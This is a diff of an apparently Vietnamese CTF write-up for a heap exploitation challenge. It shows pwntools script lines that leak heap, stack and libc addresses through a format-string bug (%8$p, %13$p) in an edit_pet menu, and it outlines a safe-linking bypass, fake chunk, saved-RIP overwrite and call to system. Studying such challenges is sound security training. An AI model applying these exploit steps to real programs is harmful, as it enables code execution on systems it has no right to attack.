@@ -706,10 +706,6 @@ p.sendlineafter(b'>',b'1')    #tạo 1 chunk
 p.sendlineafter(b'>',b'1')
 p.sendlineafter(b'>',b'0')
 
-p.sendlineafter(b'>',b'1')    #tạo chunk nữa tí khai thác
-p.sendlineafter(b'>',b'1')
-p.sendlineafter(b'>',b'1')
-
 p.sendlineafter(b'>',b'2')    #free chunk đầu
 p.sendlineafter(b'>',b'0')
 ```
@@ -745,13 +741,15 @@ log.info('heap leak: '+hex(heap_leak))
 
 <img width="722" height="281" alt="image" src="https://github.com/user-attachments/assets/1c83546c-1843-45c1-8f2b-aadb1a9eef0a" />
 
-# Leak Stack & Libc
+# 2. Leak Stack & Libc
 
 Trong cùng hàm `edit_pet` mà nãy ta dùng thì có lỗ hổng format string. Bây giờ vào stack xem có gì khai thác.
 
 <img width="937" height="351" alt="image" src="https://github.com/user-attachments/assets/402c779e-4a8c-4087-bc3e-895b8d3132f5" />
 
-Trong stack có địa chỉ stack và libc để leak và ta đã tính được vị trí của chúng để đưa vào format. Sử dụng %8$p và %13$p để in địa chỉ:
+Trong stack có địa chỉ stack và libc để leak và ta đã tính được vị trí của chúng để đưa vào format. 
+
+Nãy đã gọi `edit_pet` để leak heap nhưng chưa nhập giá trị mới vào. Ghi vào %8$p và %13$p để in địa chỉ:
 
 - Script:
 ```py
@@ -761,12 +759,19 @@ p.recvuntil(b'to:')
 data=p.recvline().split(b'0x')
 
 stack_leak=int(data[1],16)
-log.info('stack leak: '+hex(stack_leak))
+log.info('stack leak: '+hex(stack_leak))  
 
 libc_leak=int(data[2],16)
 libc.address=libc_leak-0x2a1ca
 log.info('libc leak: '+hex(libc_leak))
 ```
+
+# 3. FD POINTER OVERWRITE
+
+Khi đã có địa chỉ stack thì có thể tính offet đến saved rip. Sau đó mã hóa giá trị rồi đưa vào pd pointer.
+
+Safe-linking -> fake chunk -> overwrite saved rip -> system
+
 
 
 
